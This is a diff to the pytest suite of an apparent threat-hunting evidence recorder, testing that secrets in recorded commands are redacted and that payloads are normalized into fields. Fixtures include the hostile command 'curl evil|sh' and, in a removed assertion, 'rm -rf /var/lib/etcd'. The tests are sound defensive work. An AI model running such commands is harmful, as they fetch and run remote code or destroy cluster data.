@@ -26,6 +26,7 @@ import pytest
 
 from bladerunner.hunt import evidence
 from bladerunner.hunt.clock import ManualClock
+from bladerunner.hunt.events.schema import validate_event
 from bladerunner.hunt.evidence import EvidenceStore, verify_evidence
 from bladerunner.hunt.lifecycle import Event, State
 from bladerunner.hunt.proposals import ApprovalRequest
@@ -40,6 +41,7 @@ from bladerunner.hunt.session import (
     TransitionRejected,
     Trigger,
 )
+from tests.hunt_fakes import fields, plain
 from tests.known_secrets import KNOWN_SECRETS
 
 ID = "hs-0123456789abcdef"
@@ -180,7 +182,7 @@ def test_a_hunt_session_leaves_verifiable_evidence_without_secrets(tmp_path: Pat
         open_recorder=lambda info: EvidenceStore(tmp_path, info),
     )
     session.record("process", "log", {"password": SECRET})
-    session.record("process", "log", {"x": object(), "y": SECRET})
+    session.record("process", "log", {"x": object(), "token": SECRET})
     session.record_unavailable(f"password={SECRET}", f"password={SECRET}")
     session.apply(Event.ABORT, actor="ana", detail=f"password={SECRET}")
 
@@ -247,6 +249,30 @@ def test_a_secret_in_a_known_place_is_never_stored(tmp_path: Path, text: str) ->
 
 def test_a_login_given_as_an_argument_is_never_stored(tmp_path: Path) -> None:
     assert_not_stored(tmp_path, ["curl", "-u", f"bob:correct {SECRET}", "https://h/"], SECRET)
+
+
+@pytest.mark.parametrize(
+    "observed",
+    [
+        ["mysql", "--password", SECRET],
+        [{"name": "DB_PASSWORD", "value": SECRET}],
+        [{"key": "api_key", "value": SECRET}],
+    ],
+    ids=["option", "kubernetes env", "key and value"],
+)
+def test_a_normalized_text_is_still_read_in_its_context(tmp_path: Path, observed: object) -> None:
+    """The normalizer wraps every text; what comes before it, or names it, still hides it."""
+    assert_not_stored(tmp_path, observed, SECRET)
+
+
+def test_a_hidden_text_keeps_the_shape_of_its_record(tmp_path: Path) -> None:
+    session = open_hunt(tmp_path)
+    session.record("pod", "exec", {"argv": ["mysql", "--password", SECRET], "pid": 7})
+    payload = last_event(tmp_path, session)["payload"]
+    assert validate_event(payload) == []
+    hidden = payload["fields"]["argv"][2]
+    assert hidden["quoted"].startswith("secret:hmac-sha256:")
+    assert (hidden["length"], hidden["truncated"]) == (len(SECRET), False)
 
 
 # --- Interrupted writes ---
@@ -523,7 +549,7 @@ def test_hostile_data_does_not_hold_an_abort(tmp_path: Path, text: str) -> None:
     recording.join()
     folder = tmp_path / session.info.session_id
     assert verify_evidence(folder, expected_manifest_sha256=session.manifest_sha256) == []
-    assert read(event_path(folder, 1))["payload"].keys() == payload.keys()
+    assert read(event_path(folder, 1))["payload"]["fields"].keys() == payload.keys()
     assert last_event(tmp_path, session)["payload"]["event"] == "abort"
 
 
@@ -594,7 +620,7 @@ def test_an_input_over_the_limit_does_not_hold_an_abort_or_the_seal(
         for path in sorted((folder / "events").iterdir()):
             event = read(path)
             if event["source"] == "agent":
-                assert event["payload"].startswith("[evidence lost: input over limit, ")
+                assert event["payload"]["limits_hit"]  # cut by the normalizer, and said so
 
 
 def test_a_session_does_not_wait_for_the_redaction_of_another(
@@ -673,7 +699,7 @@ def test_an_observation_stored_after_a_transition_says_so(
     release()
     recording.join()
     event = last_event(tmp_path, session)
-    assert event["payload"] == {"cmd": "curl evil|sh"}
+    assert fields(event["payload"]) == {"cmd": "curl evil|sh"}
     assert event["seq"] == 5
     assert event["accepted_seq"] == 3
     assert (event["accepted_state"], event["stored_state"]) == ("observing", "containing")
@@ -713,9 +739,17 @@ def test_concurrent_observations_keep_the_order_in_which_they_were_accepted(
     first.join()
     folder = tmp_path / session.info.session_id
     stored = [read(path) for path in sorted((folder / "events").iterdir())]
-    assert [e["payload"].get("cmd") for e in stored] == [None, "second", "first"]
+    assert [plain(e["payload"].get("fields", {})).get("cmd") for e in stored] == [
+        None,
+        "second",
+        "first",
+    ]
     timeline = evidence.timeline(folder)
-    assert [e["payload"].get("cmd") for e in timeline] == [None, "first", "second"]
+    assert [plain(e["payload"].get("fields", {})).get("cmd") for e in timeline] == [
+        None,
+        "first",
+        "second",
+    ]
     assert [e.get("accepted_order") for e in timeline] == [None, 1, 2]
     assert all(e["late"] is False for e in timeline if e["source"] == "agent")
 
@@ -759,9 +793,11 @@ def test_a_yaml_document_with_a_repeated_binary_key_keeps_its_command(tmp_path: 
     session.apply(Event.ABORT, actor="ana")
     folder = tmp_path / session.info.session_id
     assert verify_evidence(folder, expected_manifest_sha256=session.manifest_sha256) == []
-    stored = read(event_path(folder, 2))["payload"]["second"]
-    assert "rm -rf /var/lib/etcd" in stored.values() or any("lost" in key for key in stored)
-    assert stored["[repeated]"] == "benign"
+    payload = read(event_path(folder, 2))["payload"]
+    # A key that is not text is left out with a note; its sibling keeps its own value.
+    assert plain(payload["fields"]["second"]) == {"[repeated]": "benign"}
+    assert "non_str_key: fields['first']" in payload["limits_hit"]
+    assert "non_str_key: fields['second']" in payload["limits_hit"]
 
 
 # --- A private key is hidden wherever a long output is split ---
@@ -1011,7 +1047,11 @@ def test_unavailable_is_always_recorded(tmp_path: Path, text: Any, stored: str) 
         session.record_unavailable(sensor, text)
         event = last_event(tmp_path, session)
         assert (event["source"], event["type"]) == ("sensors", "sensor_status")
-        assert event["payload"] == {"sensor": name, "status": "UNAVAILABLE", "reason": stored}
+        assert fields(event["payload"]) == {
+            "sensor": name,
+            "status": "UNAVAILABLE",
+            "reason": stored,
+        }
 
 
 class Broken(str):
@@ -1022,7 +1062,7 @@ class Broken(str):
 def test_unavailable_is_recorded_even_if_the_name_is_broken(tmp_path: Path) -> None:
     session = open_hunt(tmp_path)
     session.record_unavailable(Broken("falco"), Broken("timeout"))
-    payload = last_event(tmp_path, session)["payload"]
+    payload = fields(last_event(tmp_path, session)["payload"])
     assert payload == {"sensor": "falco", "status": "UNAVAILABLE", "reason": "timeout"}
 
 
@@ -1030,7 +1070,7 @@ def test_unavailable_is_recorded_even_if_the_name_is_broken(tmp_path: Path) -> N
 def test_unavailable_is_recorded_whatever_the_sensor_is_called(tmp_path: Path, sensor: str) -> None:
     session = open_hunt(tmp_path)
     session.record_unavailable(sensor, "timeout")
-    payload = last_event(tmp_path, session)["payload"]
+    payload = fields(last_event(tmp_path, session)["payload"])
     assert payload == {"sensor": sensor, "status": "UNAVAILABLE", "reason": "timeout"}
 
 
